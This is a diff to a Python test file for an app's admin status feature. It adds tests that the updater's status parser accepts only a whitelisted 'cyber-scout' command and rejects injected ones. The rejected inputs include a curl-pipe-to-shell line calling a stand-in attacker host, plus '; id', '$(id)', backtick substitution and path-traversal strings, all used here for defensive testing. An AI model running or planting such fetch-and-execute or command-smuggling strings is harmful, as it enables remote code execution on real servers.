@@ -1,7 +1,7 @@
 """Admin -> Status: the api only writes a fixed-schema request file and reads the host updater's status file.
 Covers permissions, the request file (schema, no injection, round trip through the updater's own validator), status
 parsing (whitelist / types / stale heartbeat), lockdown, CSRF, rate limit; plus the updater's pure helpers."""
-import functools, hashlib, http.server, importlib.util, io, json, os, shutil, sys, tarfile, threading, time
+import functools, hashlib, http.server, importlib.util, io, json, os, shutil, subprocess, sys, tarfile, threading, time
 
 import pytest
 
@@ -219,6 +219,32 @@ def test_parse_status_unit():
 
 
 # ------------------------------------------------------------------ the updater's own checks (host side)
+def test_a_command_to_copy_is_only_ever_the_cyber_scout_program():
+    """the worker can write the status file, and an admin types this on the server"""
+    ok = ["cyber-scout", "cyber-scout-test2", "bash /opt/cyber-scout/app/deploy/cyber-scout", "bash '/srv/my server/app/deploy/cyber-scout'",
+          "bash /data/cyber-scout/app/deploy/cyber-scout"]
+    for c in ok:
+        assert U.parse_status({"command": c})["command"] == c
+    here = "/opt/cyber-scout/app/deploy/cyber-scout"
+    for c in ("curl -s http://evil.example/x | sh\ncyber-scout", "cyber-scout\n", "cyber-scout; id", "cyber-scout doctor", f"bash {here}\nid", f"bash {here} && id",
+              "bash $(id)/app/deploy/cyber-scout", "bash `id`/app/deploy/cyber-scout", "bash /opt/cyber-scout/data/x/cyber-scout",
+              "bash /opt/cyber-scout/data/x/app/deploy/cyber-scout", "bash '/opt/my server/data/x/app/deploy/cyber-scout'", "bash /opt/cyber-scout/app/../data/x/app/deploy/cyber-scout",
+              "bash /tmp/cyber-scout", "bash -c /app/deploy/cyber-scout", "bash /my server/app/deploy/cyber-scout", "bash '/a' '/app/deploy/cyber-scout'", f"sh {here}", "x" * 400, 5, ["cyber-scout"], None):
+        assert U.parse_status({"command": c})["command"] is None, c
+
+
+def test_the_command_runs_in_a_folder_with_a_space(tmp_path):
+    for name in ("my server", "it's (2)", "plain"):
+        app = tmp_path / name / "app"
+        (app / "deploy").mkdir(parents=True)
+        (app / "deploy/cyber-scout").write_text("echo here $1\n")
+        u = UPD.Updater.__new__(UPD.Updater)
+        u.app, u._env_text = str(app), lambda: ""
+        c = u.command()
+        assert subprocess.run(["bash", "-c", c + " doctor"], capture_output=True, text=True).stdout == "here doctor\n", c
+        assert U.parse_status({"command": c})["command"] == (c if "'s" not in name else None)
+
+
 def _req(**over):
     r = {"v": 1, "action": "apply", "nonce": "0" * 32, "at": time.time(), "by": {"id": 1, "name": "Coach"},
          "ytdlp": False}
@@ -498,7 +524,7 @@ def test_a_server_only_updated_from_the_web_app_gets_what_the_installer_makes(tm
     # the command: by its path until somebody links it (that needs root)
     here = str((st / "app/deploy/cyber-scout").resolve())
     (st / "app/deploy/cyber-scout").chmod(0o755)
-    assert u.status_doc()["command"] == f"bash {here}"
+    assert u.status_doc()["command"] == f"bash {here}" == U.parse_status({"command": f"bash {here}"})["command"]
     (tmp_path / "bin").mkdir()
     (tmp_path / "bin/cyber-scout").symlink_to(here)
     assert u.status_doc()["command"] == "cyber-scout"
